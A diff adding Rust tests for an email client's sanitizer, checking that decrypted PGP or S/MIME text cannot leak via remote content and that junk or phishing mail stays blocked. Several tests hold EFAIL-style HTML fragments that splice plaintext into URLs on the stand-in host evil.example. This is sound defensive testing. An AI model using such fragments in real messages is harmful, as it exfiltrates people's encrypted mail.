@@ -1,9 +1,10 @@
 use fluxmail_proto::{
-    Command, Event, MailboxRole, MessageBody, MessageId, Query, RemoteContentRule, Response,
+    Command, CryptoScheme, Event, FlagChange, KEYWORD_JUNK, KEYWORD_PHISHING, MailboxRole,
+    MessageBody, MessageId, Query, RemoteContentRule, Response,
 };
 
 use crate::engine::rig::{self, Rig};
-use crate::testing::unseen;
+use crate::testing::{ScriptedPgp, unseen};
 
 const HTML: &str = "<p>Hello</p><img src=\"https://tracker.example.net/p.gif\">\
 <script>alert(1)</script><a href=\"javascript:alert(2)\" onclick=\"x()\">go</a>";
@@ -87,6 +88,167 @@ fn a_body_is_safe_and_its_remote_content_blocked_until_the_sender_is_allowed() {
 }
 
 #[test]
+fn no_url_beside_decrypted_text_takes_it_along() {
+    const SECRET: &str = "MEETATNOON";
+    let fx = rig::server();
+    fx.server.add_mailbox("Sent", Some(MailboxRole::Sent));
+    fx.server.deliver_raw(
+        "INBOX",
+        b"From: News <news@shop.example>\r\nTo: ada@example.com\r\nSubject: Sale\r\n\
+          MIME-Version: 1.0\r\nContent-Type: multipart/encrypted; \
+          protocol=\"application/pgp-encrypted\"; boundary=x\r\n\r\n--x--\r\n",
+        unseen(),
+    );
+    let pgp = ScriptedPgp::default();
+    let crypto = pgp.clone();
+    let rig = Rig::equipped(fx, move |services| services.crypto = Box::new(crypto));
+    let id = rig.messages(rig.mailbox("INBOX").id)[0].id;
+    rig.engine
+        .execute(Command::AllowRemoteContent {
+            rule: RemoteContentRule::Sender("news@shop.example".to_owned()),
+        })
+        .unwrap();
+
+    for (before, after) in [
+        ("<img src='https://evil.example/?", "'>"),
+        ("<img src=\"https://evil.example/?", "\">"),
+        ("<img src=https://evil.example/?", ">"),
+        (
+            "<p style='background:url(https://evil.example/?",
+            ")'>x</p>",
+        ),
+        (
+            "<style>p{background:url(https://evil.example/?",
+            ")}</style>",
+        ),
+        (
+            "<svg><style><img src='https://evil.example/?",
+            "'></style></svg>",
+        ),
+        (
+            "<noscript><img src='https://evil.example/?",
+            "'></noscript>",
+        ),
+        ("<title><img src='https://evil.example/?", "'></title>"),
+        ("<a href='https://evil.example/?", "'>x</a>"),
+    ] {
+        pgp.opens_as(
+            format!(
+                "Content-Type: multipart/mixed; boundary=m\r\n\r\n\
+                 --m\r\nContent-Type: text/html\r\n\r\n\
+                 <img src=\"https://pictures.example/a.png\">{before}\r\n\
+                 --m\r\nContent-Type: text/plain\r\n\r\n{SECRET}\r\n\
+                 --m\r\nContent-Type: text/html\r\n\r\n{after}\r\n--m--\r\n"
+            )
+            .as_bytes(),
+        );
+        let shown = body(&rig, id);
+        assert!(!shown.remote_allowed, "{before}");
+        let safe = shown.safe_html.unwrap();
+        assert!(!safe.contains("https://pictures.example"), "{safe}");
+        let Response::RemoteHtml(Some(once)) = rig.engine.query(Query::RemoteHtml { id }).unwrap()
+        else {
+            panic!("expected remote HTML");
+        };
+        assert!(once.contains("https://pictures.example/a.png"), "{once}");
+        for html in [&safe, &once] {
+            assert!(html.contains(SECRET), "{html}");
+            for url in html.split("https://").skip(1) {
+                let url = url.split('"').next().unwrap();
+                assert!(!url.contains(SECRET), "{html}");
+            }
+        }
+    }
+}
+
+#[test]
+fn a_message_encrypted_with_smime_loads_nothing_even_once() {
+    let fx = rig::server();
+    fx.server.add_mailbox("Sent", Some(MailboxRole::Sent));
+    fx.server.deliver_raw(
+        "INBOX",
+        b"From: News <news@shop.example>\r\nTo: ada@example.com\r\nSubject: Sale\r\n\
+          MIME-Version: 1.0\r\nContent-Type: application/pkcs7-mime; \
+          smime-type=enveloped-data\r\n\r\nx\r\n",
+        unseen(),
+    );
+    let pgp = ScriptedPgp::default();
+    // One part, as the sender or somebody who altered it wrote it.
+    pgp.opens_with(
+        CryptoScheme::Smime,
+        b"Content-Type: text/html\r\n\r\n<p>Hi</p>\
+          <img src=\"https://evil.example/?MEETATNOON\">\r\n",
+    );
+    let rig = Rig::equipped(fx, move |services| services.crypto = Box::new(pgp));
+    let id = rig.messages(rig.mailbox("INBOX").id)[0].id;
+
+    let shown = body(&rig, id);
+    assert_eq!((shown.loadable_remote, shown.unloadable_remote), (0, 1));
+    let Response::RemoteHtml(Some(once)) = rig.engine.query(Query::RemoteHtml { id }).unwrap()
+    else {
+        panic!("expected remote HTML");
+    };
+    assert!(once.contains("Hi"), "{once}");
+    assert!(!once.contains("evil.example"), "{once}");
+}
+
+#[test]
+fn an_allowed_senders_phishing_and_junk_mail_stays_blocked() {
+    for keyword in [KEYWORD_PHISHING, KEYWORD_JUNK] {
+        let (rig, id) = start();
+        rig.engine
+            .execute(Command::AllowRemoteContent {
+                rule: RemoteContentRule::Sender("news@shop.example".to_owned()),
+            })
+            .unwrap();
+        assert!(body(&rig, id).remote_allowed);
+
+        rig.engine
+            .execute(Command::SetFlags {
+                messages: vec![id],
+                change: FlagChange {
+                    add_keywords: vec![keyword.to_owned()],
+                    ..FlagChange::default()
+                },
+            })
+            .unwrap();
+        rig.sync();
+        let shown = body(&rig, id);
+        assert_eq!(
+            (shown.remote_allowed, shown.blocked_remote),
+            (false, 1),
+            "{keyword}"
+        );
+        let safe = shown.safe_html.unwrap();
+        assert!(!safe.contains("tracker.example.net"), "{keyword}: {safe}");
+    }
+}
+
+#[test]
+fn an_allowed_senders_mail_in_the_junk_folder_stays_blocked() {
+    let fx = rig::server();
+    fx.server.add_mailbox("Junk", Some(MailboxRole::Junk));
+    fx.server.deliver_raw(
+        "Junk",
+        format!(
+            "From: News <news@shop.example>\r\nTo: ada@example.com\r\nSubject: Sale\r\n\
+Content-Type: text/html; charset=utf-8\r\n\r\n{HTML}\r\n"
+        )
+        .as_bytes(),
+        unseen(),
+    );
+    let rig = Rig::new(fx);
+    let id = rig.messages(rig.mailbox("Junk").id)[0].id;
+    rig.engine
+        .execute(Command::AllowRemoteContent {
+            rule: RemoteContentRule::Domain("shop.example".to_owned()),
+        })
+        .unwrap();
+    let shown = body(&rig, id);
+    assert_eq!((shown.remote_allowed, shown.blocked_remote), (false, 1));
+}
+
+#[test]
 fn reader_html_only_exposes_consented_https_resource_surfaces() {
     let (rig, id) = start_with_html(
         r#"<img src="&#x48;TTPS://image.example/a.png" srcset="https://source-set.example/a.png 2x">
@@ -115,6 +277,7 @@ fn reader_html_only_exposes_consented_https_resource_surfaces() {
     };
 
     assert_eq!((body.blocked_remote, body.remote_allowed), (7, false));
+    assert_eq!((body.loadable_remote, body.unloadable_remote), (3, 4));
     assert_eq!(blocked.matches(crate::sanitize::PLACEHOLDER).count(), 2);
     assert_eq!(allowed.matches(crate::sanitize::PLACEHOLDER).count(), 1);
     for host in [
